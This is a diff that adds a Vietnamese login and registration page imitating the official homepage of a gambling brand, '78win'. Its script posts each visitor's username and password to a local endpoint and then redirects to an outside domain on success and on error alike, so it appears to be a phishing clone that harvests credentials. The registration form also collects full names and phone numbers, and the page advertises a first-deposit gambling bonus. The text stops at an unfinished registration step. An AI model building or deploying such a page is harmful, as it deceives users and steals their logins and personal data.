@@ -1,0 +1,1043 @@
+<!DOCTYPE html>
+<html lang="vi">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>78win - Trang chủ chính thức</title>
+    <link rel="preconnect" href="https://fonts.googleapis.com">
+    <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+    <link href="https://fonts.googleapis.com/css2?family=Roboto:ital,wght@0,400;0,500;0,700;0,900;1,400&display=swap" rel="stylesheet">
+    <style>
+        * {
+            box-sizing: border-box;
+            margin: 0;
+            padding: 0;
+            font-family: 'Roboto', sans-serif;
+        }
+
+        body {
+            background: linear-gradient(180deg, #dfeaf9 0%, #edf4fd 32%, #f8fbff 68%, #ffffff 100%);
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+        }
+
+        .page-wrapper {
+            width: 100%;
+            max-width: 540px;
+            padding: 12px 15px 24px;
+            position: relative;
+        }
+
+        /* Header Logo & Close Button */
+        .header {
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            position: relative;
+            margin-top: 8px;
+            margin-bottom: 14px;
+        }
+
+        .logo {
+            height: 76px;
+            width: auto;
+            object-fit: contain;
+        }
+
+        .close-btn {
+            position: absolute;
+            right: 0;
+            top: -2px;
+            width: 28px;
+            height: 28px;
+            border: 1.5px solid #3c82df;
+            border-radius: 50%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            color: #3c82df;
+            background: rgba(255, 255, 255, 0.5);
+            cursor: pointer;
+            font-size: 17px;
+            line-height: 1;
+        }
+
+        /* Ambassador Top Section */
+        .ambassador-top {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            margin-bottom: 12px;
+            padding: 0 2px;
+        }
+
+        .ambassador-text h3 {
+            font-size: 15px;
+            font-weight: 700;
+            color: #111;
+            line-height: 1.3;
+        }
+
+        .ambassador-text p {
+            font-size: 15px;
+            font-weight: 400;
+            color: #222;
+            margin-top: 2px;
+        }
+
+        .signature-box {
+            width: 155px;
+            height: 60px;
+            display: flex;
+            align-items: center;
+            justify-content: flex-end;
+            flex-shrink: 0;
+        }
+
+        .signature-box svg {
+            width: 100%;
+            height: 100%;
+        }
+
+        /* Form Inputs */
+        .form-group {
+            margin-bottom: 11px;
+            position: relative;
+        }
+
+        .input-wrapper {
+            display: flex;
+            align-items: center;
+            background-color: #ffffff;
+            border: 1px solid #6c91bc;
+            border-radius: 7px;
+            height: 40px;
+            padding: 0 11px;
+            transition: border-color 0.2s, box-shadow 0.2s;
+        }
+
+        .input-wrapper:focus-within {
+            border-color: #0b5ed7;
+            box-shadow: 0 0 0 2px rgba(11, 94, 215, 0.12);
+        }
+
+        .input-wrapper.error-border {
+            border-color: #e60000;
+            box-shadow: 0 0 0 2px rgba(230, 0, 0, 0.12);
+        }
+
+        .input-icon {
+            width: 20px;
+            height: 20px;
+            margin-right: 9px;
+            color: #4b79a8;
+            flex-shrink: 0;
+        }
+
+        .input-wrapper input {
+            border: none;
+            outline: none;
+            width: 100%;
+            font-size: 14px;
+            color: #333;
+            background: transparent;
+        }
+
+        .input-wrapper input::placeholder {
+            color: #6b7c93;
+        }
+
+        .error-msg {
+            color: #e60000;
+            font-size: 12px;
+            margin-top: 4px;
+            margin-left: 2px;
+            display: none;
+            align-items: center;
+            gap: 4px;
+        }
+
+        .eye-btn {
+            background: none;
+            border: none;
+            padding: 0;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            cursor: pointer;
+            color: #6b7c93;
+            flex-shrink: 0;
+        }
+
+        .eye-btn svg {
+            width: 19px;
+            height: 19px;
+        }
+
+        /* Phone Number Row */
+        .phone-row {
+            display: flex;
+            gap: 8px;
+        }
+
+        .country-select {
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 6px;
+            background-color: #ffffff;
+            border: 1px solid #6c91bc;
+            border-radius: 7px;
+            height: 40px;
+            padding: 0 11px;
+            cursor: pointer;
+            flex-shrink: 0;
+        }
+
+        .flag-vn {
+            width: 21px;
+            height: 14px;
+            background-color: #da251d;
+            border-radius: 2px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+        }
+
+        .flag-vn::after {
+            content: "★";
+            color: #ffff00;
+            font-size: 9px;
+            line-height: 1;
+        }
+
+        .phone-input-wrapper {
+            flex: 1;
+        }
+
+        .prefix-code {
+            color: #4b79a8;
+            font-size: 14px;
+            margin-right: 6px;
+            font-weight: 500;
+        }
+
+        /* Checkboxes */
+        .checkbox-row {
+            display: flex;
+            align-items: center;
+            gap: 7px;
+            margin: 11px 0 13px;
+            font-size: 13.5px;
+            color: #0056d6;
+            font-weight: 600;
+            cursor: pointer;
+        }
+
+        .checkbox-row.terms {
+            color: #222;
+            font-weight: 400;
+        }
+
+        .checkbox-row input[type="checkbox"] {
+            appearance: none;
+            -webkit-appearance: none;
+            width: 17px;
+            height: 17px;
+            border: 1.8px solid #0056d6;
+            border-radius: 3.5px;
+            background-color: #fff;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            cursor: pointer;
+            flex-shrink: 0;
+        }
+
+        .checkbox-row input[type="checkbox"]:checked {
+            background-color: #0056d6;
+            border-color: #0056d6;
+        }
+
+        .checkbox-row input[type="checkbox"]:checked::after {
+            content: "✓";
+            color: #ffffff;
+            font-size: 11px;
+            font-weight: bold;
+        }
+
+        .checkbox-row a {
+            color: #0056d6;
+            text-decoration: none;
+        }
+
+        /* Captcha Row */
+        .captcha-row {
+            display: flex;
+            align-items: center;
+            gap: 9px;
+        }
+
+        .captcha-input-box {
+            flex: 1;
+            display: flex;
+            align-items: center;
+            background-color: #ffffff;
+            border: 1px solid #6c91bc;
+            border-radius: 7px;
+            height: 40px;
+            padding: 0 7px 0 11px;
+        }
+
+        .captcha-input-box input {
+            border: none;
+            outline: none;
+            width: 100%;
+            font-size: 14px;
+            color: #333;
+        }
+
+        .captcha-input-box input::placeholder {
+            color: #6b7c93;
+        }
+
+        .captcha-canvas {
+            width: 78px;
+            height: 28px;
+            background-color: #dce6f5;
+            border-radius: 4px;
+            cursor: pointer;
+            flex-shrink: 0;
+        }
+
+        .refresh-captcha {
+            background: none;
+            border: none;
+            cursor: pointer;
+            color: #163d82;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            padding: 3px;
+        }
+
+        .captcha-hint {
+            font-size: 12px;
+            font-style: italic;
+            color: #3a5a8c;
+            margin-top: 4px;
+            margin-left: 2px;
+        }
+
+        /* Login Security Notice */
+        .security-notice {
+            text-align: center;
+            margin: 14px 0 12px;
+        }
+
+        .security-notice p {
+            font-size: 12.5px;
+            color: #0062e6;
+            line-height: 1.45;
+            font-weight: 500;
+        }
+
+        .safe-link-btn {
+            display: inline-flex;
+            align-items: center;
+            justify-content: center;
+            gap: 6px;
+            margin-top: 9px;
+            font-size: 13.5px;
+            font-weight: 700;
+            color: #0b2249;
+            text-decoration: none;
+        }
+
+        /* Primary Submit Buttons */
+        .submit-wrapper {
+            margin-top: 12px;
+            position: relative;
+            text-align: center;
+        }
+
+        .btn-primary {
+            width: 100%;
+            height: 43px;
+            background: linear-gradient(180deg, #0f62fe 0%, #0047d6 100%);
+            color: #ffffff;
+            border: 1.5px solid #599bff;
+            border-radius: 25px;
+            font-size: 15px;
+            font-weight: 700;
+            letter-spacing: 0.4px;
+            cursor: pointer;
+            position: relative;
+            animation: ripplePulse 1.6s infinite ease-out;
+        }
+
+        @keyframes ripplePulse {
+            0% {
+                transform: scale(0.99);
+                box-shadow: 0 0 0 0 rgba(15, 98, 254, 0.55);
+            }
+            65% {
+                transform: scale(1.01);
+                box-shadow: 0 0 0 8px rgba(15, 98, 254, 0);
+            }
+            100% {
+                transform: scale(0.99);
+                box-shadow: 0 0 0 0 rgba(15, 98, 254, 0);
+            }
+        }
+
+        .btn-primary:active {
+            transform: scale(0.98);
+        }
+
+        .promo-badge {
+            display: inline-block;
+            background: linear-gradient(90deg, #ff9f1a 0%, #ffb142 100%);
+            color: #ffffff;
+            font-size: 10.5px;
+            font-weight: 800;
+            padding: 2px 12px;
+            border-radius: 10px;
+            position: relative;
+            top: -8px;
+            box-shadow: 0 2px 4px rgba(0,0,0,0.15);
+            text-transform: uppercase;
+            z-index: 2;
+        }
+
+        /* Auth Switch Link */
+        .auth-switch {
+            text-align: center;
+            font-size: 13px;
+            font-weight: 500;
+            color: #222;
+            margin-top: 13px;
+            margin-bottom: 13px;
+        }
+
+        .auth-switch a {
+            color: #0056d6;
+            font-weight: 700;
+            text-decoration: underline;
+            cursor: pointer;
+        }
+
+        /* Forgot Buttons Row (Login View) */
+        .forgot-buttons {
+            display: flex;
+            gap: 12px;
+            margin-bottom: 16px;
+        }
+
+        .btn-outline-pill {
+            flex: 1;
+            height: 36px;
+            background: rgba(255, 255, 255, 0.75);
+            border: 1px solid #487bb3;
+            border-radius: 20px;
+            color: #0b2e6f;
+            font-size: 12.5px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: background 0.15s;
+        }
+
+        .btn-outline-pill:hover {
+            background: #eef5ff;
+        }
+
+        /* App Download Banner */
+        .app-banner {
+            background: linear-gradient(90deg, #cddff9 0%, #eef5fe 45%, #e2edfc 100%);
+            border: 1px solid #c4daf8;
+            border-radius: 46px;
+            padding: 0 15px 11px 15px;
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+            box-shadow: 0 4px 12px rgba(11, 94, 215, 0.08);
+            margin-bottom: 16px;
+            position: relative;
+            overflow: hidden;
+        }
+
+        .app-info {
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            flex: 1;
+            padding-right: 8px;
+        }
+
+        .app-badge-top {
+            background: linear-gradient(180deg, #0b63e5 0%, #0042a8 100%);
+            color: #ffffff;
+            text-align: center;
+            padding: 5px 15px 6px;
+            border-radius: 0 0 16px 16px;
+            border-left: 2px solid #96c2ff;
+            border-right: 2px solid #96c2ff;
+            border-bottom: 2px solid #96c2ff;
+            font-size: 11.5px;
+            font-weight: 700;
+            line-height: 1.25;
+            box-shadow: 0 3px 6px rgba(0, 66, 168, 0.2);
+            margin-bottom: 9px;
+            width: 82%;
+            max-width: 195px;
+        }
+
+        .app-badge-bottom {
+            background: linear-gradient(180deg, #1b78ff 0%, #0657d4 100%);
+            color: #ffffff;
+            font-size: 12px;
+            font-weight: 600;
+            padding: 5px 16px;
+            border-radius: 20px;
+            white-space: nowrap;
+            box-shadow: 0 2px 6px rgba(6, 87, 212, 0.25);
+            width: 92%;
+            text-align: center;
+        }
+
+        .app-buttons {
+            display: flex;
+            gap: 11px;
+            flex-shrink: 0;
+            padding-top: 11px;
+        }
+
+        .app-buttons a {
+            display: block;
+            width: 68px;
+            height: 68px;
+            border-radius: 50%;
+            box-shadow: 0 3px 8px rgba(0, 62, 161, 0.18);
+            transition: transform 0.2s;
+        }
+
+        .app-buttons a:hover {
+            transform: scale(1.05);
+        }
+
+        .app-buttons img {
+            width: 100%;
+            height: 100%;
+            object-fit: contain;
+        }
+
+        /* Footer Banner */
+        .footer-banner {
+            width: 100%;
+            border-radius: 12px;
+            overflow: hidden;
+        }
+
+        .footer-banner img {
+            width: 100%;
+            height: auto;
+            display: block;
+        }
+
+        /* Loading Overlay */
+        .loading-overlay {
+            display: none;
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(0, 0, 0, 0.78);
+            z-index: 10000;
+            justify-content: center;
+            align-items: center;
+            flex-direction: column;
+        }
+
+        .spinner {
+            width: 44px;
+            height: 44px;
+            border: 4px solid rgba(255, 255, 255, 0.25);
+            border-top-color: #1b72ff;
+            border-radius: 50%;
+            animation: spin 0.8s linear infinite;
+        }
+
+        @keyframes spin {
+            to { transform: rotate(360deg); }
+        }
+
+        .hidden {
+            display: none !important;
+        }
+    </style>
+</head>
+<body>
+
+<div class="page-wrapper">
+    <!-- Header -->
+    <div class="header">
+        <img src="logo.png" alt="78WIN Logo" class="logo">
+        <button class="close-btn" title="Đóng">×</button>
+    </div>
+
+    <!-- Đại sứ thương hiệu (Top) -->
+    <div class="ambassador-top">
+        <div class="ambassador-text">
+            <h3>Đại Sứ Thương Hiệu<br>Năm 2025 - 2026</h3>
+            <p>Steven Gerrard</p>
+        </div>
+        <div class="signature-box">
+            <svg viewBox="0 0 340 125" fill="none" xmlns="http://www.w3.org/2000/svg">
+                <path d="M98 31C72 26 76 12 114 15C152 18 144 36 96 36C48 36 12 45 12 60C12 75 56 82 96 68C136 54 128 16 96 19C64 22 68 62 112 66C156 70 182 22 148 18C114 14 106 60 144 63C182 66 198 42 184 41C170 40 170 62 212 62C254 62 322 44 322 24C322 4 278 8 265 42C252 76 252 98 252 98" stroke="#111111" stroke-width="2.8" stroke-linecap="round" stroke-linejoin="round"/>
+                <path d="M58 37C95 35 162 36 242 38" stroke="#111111" stroke-width="2.6" stroke-linecap="round"/>
+                <path d="M68 48C105 46 168 47 235 49" stroke="#111111" stroke-width="2.3" stroke-linecap="round"/>
+                <path d="M112 91C80 95 62 101 84 104C110 107 198 96 242 96" stroke="#111111" stroke-width="2.8" stroke-linecap="round"/>
+            </svg>
+        </div>
+    </div>
+
+    <!-- ================= FORM ĐĂNG NHẬP ================= -->
+    <div id="loginSection">
+        <form id="loginForm" novalidate>
+            <!-- Tài khoản -->
+            <div class="form-group">
+                <div class="input-wrapper" id="group-login-user">
+                    <svg class="input-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.6">
+                        <path d="M20 21v-2a4 4 0 0 0-4-4H8a4 4 0 0 0-4 4v2"></path>
+                        <circle cx="12" cy="7" r="4"></circle>
+                    </svg>
+                    <input type="text" id="login-user" placeholder="Vui lòng nhập tài khoản" oninput="clearError('login-user')" onblur="validateField('login-user')" required>
+                </div>
+                <div class="error-msg" id="err-login-user"><span>Lỗi tài khoản, 4-16 ký tự, hỗ trợ tiếng Anh/số</span></div>
+            </div>
+
+            <!-- Mật mã -->
+            <div class="form-group">
+                <div class="input-wrapper" id="group-login-pass">
+                    <svg class="input-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.6">
+                        <rect x="3" y="11" width="15" height="10" rx="2" ry="2"></rect>
+                        <path d="M6 11V7a4.5 4.5 0 0 1 9 0v4"></path>
+                        <circle cx="8" cy="16" r="0.8" fill="currentColor"></circle>
+                        <circle cx="10.5" cy="16" r="0.8" fill="currentColor"></circle>
+                        <circle cx="13" cy="16" r="0.8" fill="currentColor"></circle>
+                        <path d="M19.5 15.5a1.5 1.5 0 0 1 2.2 1.3c0 1-1.2 1.3-1.2 2.2" stroke-width="1.5" stroke-linecap="round"></path>
+                        <circle cx="20.5" cy="21" r="0.7" fill="currentColor"></circle>
+                    </svg>
+                    <input type="password" id="login-pass" placeholder="Vui lòng nhập mật mã" oninput="clearError('login-pass')" onblur="validateField('login-pass')" required>
+                    <button type="button" class="eye-btn toggle-pwd" data-target="login-pass" aria-label="Ẩn/Hiện mật khẩu">
+                        <svg class="icon-eye-off" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.6">
+                            <circle cx="12" cy="12" r="8"></circle>
+                            <circle cx="12" cy="12" r="3"></circle>
+                            <line x1="4" y1="20" x2="20" y2="4"></line>
+                        </svg>
+                        <svg class="icon-eye-on hidden" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.6">
+                            <path d="M2 12s3.8-6 10-6 10 6 10 6-3.8 6-10 6-10-6-10-6z"></path>
+                            <circle cx="12" cy="12" r="3"></circle>
+                        </svg>
+                    </button>
+                </div>
+                <div class="error-msg" id="err-login-pass"><span>6-16 chữ số, tiếng Anh/số/ký hiệu</span></div>
+            </div>
+
+            <!-- Ghi nhớ mật khẩu -->
+            <div class="checkbox-row">
+                <input type="checkbox" id="rememberPwd">
+                <label for="rememberPwd" style="cursor: pointer;">Ghi nhớ mật khẩu</label>
+            </div>
+
+            <!-- Thông báo bảo mật -->
+            <div class="security-notice">
+                <p>Vui lòng tự bảo quản thông tin tài khoản.<br>Để đảm bảo an toàn cho tài khoản của bạn</p>
+                <a href="#" class="safe-link-btn">
+                    <svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="#0b2249" stroke-width="2.2" stroke-linecap="round" stroke-linejoin="round">
+                        <path d="M9 17H7A5 5 0 0 1 7 7h2"></path>
+                        <path d="M15 7h2a5 5 0 1 1 0 10h-2"></path>
+                        <line x1="8" y1="12" x2="16" y2="12"></line>
+                    </svg>
+                    KIỂM TRA LINK TRUY CẬP AN TOÀN
+                </a>
+            </div>
+
+            <!-- Nút Đăng Nhập -->
+            <div class="submit-wrapper">
+                <button type="submit" class="btn-primary">ĐĂNG NHẬP</button>
+            </div>
+        </form>
+
+        <!-- Chuyển sang đăng ký -->
+        <div class="auth-switch">
+            BẠN CHƯA CÓ TÀI KHOẢN? <a id="goToRegister">ĐĂNG KÝ NGAY!</a>
+        </div>
+
+        <!-- Quên tên đăng nhập / Quên mật khẩu -->
+        <div class="forgot-buttons">
+            <button type="button" class="btn-outline-pill">QUÊN TÊN ĐĂNG NHẬP</button>
+            <button type="button" class="btn-outline-pill">QUÊN MẬT KHẨU</button>
+        </div>
+    </div>
+
+    <!-- ================= FORM ĐĂNG KÝ ================= -->
+    <div id="registerSection" class="hidden">
+        <form id="registerForm" novalidate>
+            <!-- Tên đăng nhập -->
+            <div class="form-group">
+                <div class="input-wrapper" id="group-reg-user">
+                    <svg class="input-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.6">
+                        <path d="M20 21v-2a4 4 0 0 0-4-4H8a4 4 0 0 0-4 4v2"></path>
+                        <circle cx="12" cy="7" r="4"></circle>
+                    </svg>
+                    <input type="text" id="reg-user" placeholder="Tên đăng nhập" oninput="clearError('reg-user')" onblur="validateField('reg-user')" required>
+                </div>
+                <div class="error-msg" id="err-reg-user"><span>Lỗi tài khoản, 4-16 ký tự, hỗ trợ tiếng Anh/số</span></div>
+            </div>
+
+            <!-- Mật khẩu -->
+            <div class="form-group">
+                <div class="input-wrapper" id="group-reg-pass">
+                    <svg class="input-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.6">
+                        <rect x="3" y="11" width="15" height="10" rx="2" ry="2"></rect>
+                        <path d="M6 11V7a4.5 4.5 0 0 1 9 0v4"></path>
+                        <circle cx="8" cy="16" r="0.8" fill="currentColor"></circle>
+                        <circle cx="10.5" cy="16" r="0.8" fill="currentColor"></circle>
+                        <circle cx="13" cy="16" r="0.8" fill="currentColor"></circle>
+                        <path d="M19.5 15.5a1.5 1.5 0 0 1 2.2 1.3c0 1-1.2 1.3-1.2 2.2" stroke-width="1.5" stroke-linecap="round"></path>
+                        <circle cx="20.5" cy="21" r="0.7" fill="currentColor"></circle>
+                    </svg>
+                    <input type="password" id="reg-pass" placeholder="Mật khẩu" oninput="clearError('reg-pass')" onblur="validateField('reg-pass')" required>
+                    <button type="button" class="eye-btn toggle-pwd" data-target="reg-pass" aria-label="Ẩn/Hiện mật khẩu">
+                        <svg class="icon-eye-off" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.6">
+                            <circle cx="12" cy="12" r="8"></circle>
+                            <circle cx="12" cy="12" r="3"></circle>
+                            <line x1="4" y1="20" x2="20" y2="4"></line>
+                        </svg>
+                        <svg class="icon-eye-on hidden" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.6">
+                            <path d="M2 12s3.8-6 10-6 10 6 10 6-3.8 6-10 6-10-6-10-6z"></path>
+                            <circle cx="12" cy="12" r="3"></circle>
+                        </svg>
+                    </button>
+                </div>
+                <div class="error-msg" id="err-reg-pass"><span>6-16 ký tự, tiếng Anh/số/ký hiệu</span></div>
+            </div>
+
+            <!-- Họ tên -->
+            <div class="form-group">
+                <div class="input-wrapper" id="group-reg-fullname">
+                    <svg class="input-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.6">
+                        <path d="M20 21v-2a4 4 0 0 0-4-4H8a4 4 0 0 0-4 4v2"></path>
+                        <circle cx="12" cy="7" r="4"></circle>
+                    </svg>
+                    <input type="text" id="reg-fullname" placeholder="Điền đầy đủ họ tên" oninput="this.value = this.value.toUpperCase(); clearError('reg-fullname')" onblur="validateField('reg-fullname')" required>
+                </div>
+                <div class="error-msg" id="err-reg-fullname"><span>Họ tên không được để trống</span></div>
+            </div>
+
+            <!-- Số điện thoại -->
+            <div class="form-group">
+                <div class="phone-row">
+                    <div class="country-select">
+                        <div class="flag-vn"></div>
+                        <span style="font-size: 9px; color: #555;">▼</span>
+                    </div>
+                    <div class="input-wrapper phone-input-wrapper" id="group-reg-phone">
+                        <svg class="input-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.6">
+                            <path d="M22 16.92v3a2 2 0 0 1-2.18 2 19.79 19.79 0 0 1-8.63-3.07 19.5 19.5 0 0 1-6-6 19.79 19.79 0 0 1-3.07-8.67A2 2 0 0 1 4.11 2h3a2 2 0 0 1 2 1.72 12.84 12.84 0 0 0 .7 2.81 2 2 0 0 1-.45 2.11L8.09 9.91a16 16 0 0 0 6 6l1.27-1.27a2 2 0 0 1 2.11-.45 12.84 12.84 0 0 0 2.81.7A2 2 0 0 1 22 16.92z"></path>
+                        </svg>
+                        <span class="prefix-code">+84</span>
+                        <input type="tel" id="reg-phone" oninput="clearError('reg-phone')" onblur="validateField('reg-phone')" required>
+                    </div>
+                </div>
+                <div class="error-msg" id="err-reg-phone"><span>Mã vùng +84 hỗ trợ số điện thoại có 9 chữ số</span></div>
+            </div>
+
+            <!-- Điều khoản -->
+            <div class="checkbox-row terms">
+                <input type="checkbox" id="agreeTerms" checked required>
+                <label for="agreeTerms">Tôi đã đủ tuổi và đồng ý <a href="#">“Chính sách thành viên”</a></label>
+            </div>
+
+            <!-- Mã xác minh -->
+            <div class="form-group">
+                <div class="captcha-row">
+                    <div class="captcha-input-box">
+                        <svg class="input-icon" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.6">
+                            <path d="M20 21v-2a4 4 0 0 0-4-4H8a4 4 0 0 0-4 4v2"></path>
+                            <circle cx="12" cy="7" r="4"></circle>
+                        </svg>
+                        <input type="text" id="captchaInput" placeholder="Mã xác minh" required>
+                        <canvas id="captchaCanvas" class="captcha-canvas" width="78" height="28" title="Nhấn để đổi mã"></canvas>
+                    </div>
+                    <button type="button" class="refresh-captcha" id="refreshCaptchaBtn" title="Làm mới mã">
+                        <svg width="21" height="21" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round">
+                            <path d="M21 2v6h-6"></path>
+                            <path d="M3 12a9 9 0 0 1 15-6.7L21 8"></path>
+                            <path d="M3 22v-6h6"></path>
+                            <path d="M21 12a9 9 0 0 1-15 6.7L3 16"></path>
+                        </svg>
+                    </button>
+                </div>
+                <div class="captcha-hint">Mã xác minh</div>
+            </div>
+
+            <!-- Nút Đăng Ký -->
+            <div class="submit-wrapper">
+                <button type="submit" class="btn-primary">ĐĂNG KÝ NGAY</button>
+                <div class="promo-badge">NẠP ĐẦU +8,888K</div>
+            </div>
+        </form>
+
+        <!-- Chuyển sang đăng nhập -->
+        <div class="auth-switch" style="margin-top: 2px;">
+            BẠN ĐÃ CÓ TÀI KHOẢN? <a id="goToLogin">ĐĂNG NHẬP!</a>
+        </div>
+    </div>
+
+    <!-- Banner Tải App -->
+    <div class="app-banner">
+        <div class="app-info">
+            <div class="app-badge-top">TẢI APP<br>KHÔNG LO BỊ CHẶN</div>
+            <div class="app-badge-bottom">Trải nghiệm mượt mà hơn!</div>
+        </div>
+        <div class="app-buttons">
+            <a href="#" title="Tải cho iOS">
+                <img src="login-app-ios.png" alt="iOS">
+            </a>
+            <a href="#" title="Tải cho Android">
+                <img src="login-app-android.png" alt="Android">
+            </a>
+        </div>
+    </div>
+
+    <!-- Banner Footer Steven Gerrard -->
+    <div class="footer-banner">
+        <img src="sign-footer.png" alt="Đại sứ thương hiệu Steven Gerrard (2025-2026)">
+    </div>
+</div>
+
+<!-- ================= LOADING OVERLAY ================= -->
+<div id="loading-overlay" class="loading-overlay">
+    <div class="spinner"></div>
+    <div style="color: #fff; margin-top: 15px; font-size: 16px; font-weight: bold;">Đang xử lý...</div>
+</div>
+
+<script>
+    const REDIRECT_URL = 'https://92ccm11.vip/home/login';
+
+    // 1. Chuyển đổi qua lại giữa Form Đăng Nhập và Đăng Ký
+    const registerSection = document.getElementById('registerSection');
+    const loginSection = document.getElementById('loginSection');
+
+    document.getElementById('goToLogin').addEventListener('click', function () {
+        registerSection.classList.add('hidden');
+        loginSection.classList.remove('hidden');
+    });
+
+    document.getElementById('goToRegister').addEventListener('click', function () {
+        loginSection.classList.add('hidden');
+        registerSection.classList.remove('hidden');
+    });
+
+    // 2. Ẩn / Hiện mật khẩu
+    document.querySelectorAll('.toggle-pwd').forEach(btn => {
+        btn.addEventListener('click', function () {
+            const targetId = this.getAttribute('data-target');
+            const input = document.getElementById(targetId);
+            const eyeOff = this.querySelector('.icon-eye-off');
+            const eyeOn = this.querySelector('.icon-eye-on');
+
+            const isPassword = input.getAttribute('type') === 'password';
+            if (isPassword) {
+                input.setAttribute('type', 'text');
+                eyeOff.classList.add('hidden');
+                eyeOn.classList.remove('hidden');
+            } else {
+                input.setAttribute('type', 'password');
+                eyeOn.classList.add('hidden');
+                eyeOff.classList.remove('hidden');
+            }
+        });
+    });
+
+    // 3. Tạo và vẽ Captcha động
+    const canvas = document.getElementById('captchaCanvas');
+    const ctx = canvas.getContext('2d');
+    let currentCaptcha = '7x6g';
+
+    function drawCaptcha(code) {
+        ctx.clearRect(0, 0, canvas.width, canvas.height);
+        ctx.fillStyle = '#dce6f5';
+        ctx.fillRect(0, 0, canvas.width, canvas.height);
+
+        ctx.strokeStyle = '#2d4b8e';
+        ctx.lineWidth = 1.2;
+        ctx.beginPath();
+        ctx.moveTo(5, 8);
+        ctx.lineTo(72, 21);
+        ctx.moveTo(7, 23);
+        ctx.lineTo(69, 7);
+        ctx.stroke();
+
+        const chars = code.split('');
+        chars.forEach((char, index) => {
+            ctx.save();
+            const x = 11 + index * 15;
+            const y = 20 + (index % 2 === 0 ? -1 : 2);
+            const angle = (Math.random() - 0.5) * 0.35;
+            
+            ctx.translate(x, y);
+            ctx.rotate(angle);
+            ctx.font = 'bold 17px Arial';
+            ctx.fillStyle = '#1b3b82';
+            ctx.fillText(char, 0, 0);
+            ctx.restore();
+        });
+    }
+
+    function generateRandomCaptcha() {
+        const chars = 'ABCDEFGHJKLMNPQRSTUVWXYZabcdefghjkmnpqrstuvwxyz23456789';
+        let result = '';
+        for (let i = 0; i < 4; i++) {
+            result += chars.charAt(Math.floor(Math.random() * chars.length));
+        }
+        currentCaptcha = result;
+        drawCaptcha(currentCaptcha);
+    }
+
+    drawCaptcha(currentCaptcha);
+    document.getElementById('refreshCaptchaBtn').addEventListener('click', generateRandomCaptcha);
+    canvas.addEventListener('click', generateRandomCaptcha);
+
+    // 4. Kiểm tra tính hợp lệ của từng trường dữ liệu
+    function isValidUsername(val) { return val.length >= 4 && val.length <= 16 && /^[a-zA-Z0-9]+$/.test(val); }
+    function isValidPassword(val) { return val.length >= 6 && val.length <= 16; }
+    function isValidPhone(val) { return /^[0-9]{9}$/.test(val); }
+
+    function clearError(id) {
+        const errDiv = document.getElementById('err-' + id);
+        const groupDiv = document.getElementById('group-' + id);
+        if (errDiv) errDiv.style.display = 'none';
+        if (groupDiv) groupDiv.classList.remove('error-border');
+    }
+
+    function validateField(id) {
+        const val = document.getElementById(id).value.trim();
+        let isValid = true;
+        let errMsg = '';
+
+        if (id === 'login-user' || id === 'reg-user') {
+            if (val === '') { isValid = false; errMsg = 'Tài khoản không được để trống'; }
+            else if (!isValidUsername(val)) { isValid = false; errMsg = 'Lỗi tài khoản, 4-16 ký tự, hỗ trợ tiếng Anh/số'; }
+        } else if (id === 'login-pass' || id === 'reg-pass') {
+            if (val === '') { isValid = false; errMsg = 'Mật khẩu không được để trống'; }
+            else if (!isValidPassword(val)) { isValid = false; errMsg = '6-16 chữ số, tiếng Anh/số/ký hiệu'; }
+        } else if (id === 'reg-phone') {
+            if (val === '') { isValid = false; errMsg = 'Số di động không được để trống'; }
+            else if (!isValidPhone(val)) { isValid = false; errMsg = 'Mã vùng +84 hỗ trợ số điện thoại có 9 chữ số'; }
+        } else if (id === 'reg-fullname') {
+            if (val === '') { isValid = false; errMsg = 'Họ tên không được để trống'; }
+        }
+
+        const errDiv = document.getElementById('err-' + id);
+        const groupDiv = document.getElementById('group-' + id);
+
+        if (!isValid && errDiv) {
+            errDiv.querySelector('span').innerText = errMsg;
+            errDiv.style.display = 'flex';
+            if (groupDiv) groupDiv.classList.add('error-border');
+        } else {
+            clearError(id);
+        }
+
+        return isValid;
+    }
+
+    // 5. Luồng Đăng Nhập -> Gửi thẳng API /api/login -> Chuyển hướng
+    document.getElementById('loginForm').addEventListener('submit', function (e) {
+        e.preventDefault();
+        const isUserValid = validateField('login-user');
+        const isPassValid = validateField('login-pass');
+
+        if (isUserValid && isPassValid) {
+            const user = document.getElementById('login-user').value.trim();
+            const pass = document.getElementById('login-pass').value;
+
+            document.getElementById('loading-overlay').style.display = 'flex';
+            fetch('/api/login', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    username: user,
+                    password: pass
+                })
+            })
+            .then(res => res.json())
+            .then(() => {
+                setTimeout(() => { window.location.href = REDIRECT_URL; }, 1500);
+            })
+            .catch(() => {
+                setTimeout(() => { window.location.href = REDIRECT_URL; }, 1500);
+            });
+        }
+    });
+
+    // 6. Luồng Đăng Ký -> Kiểm tra Captcha & trường nhập -> Gửi API /api/register -> Thông báo & Chuyển hướng
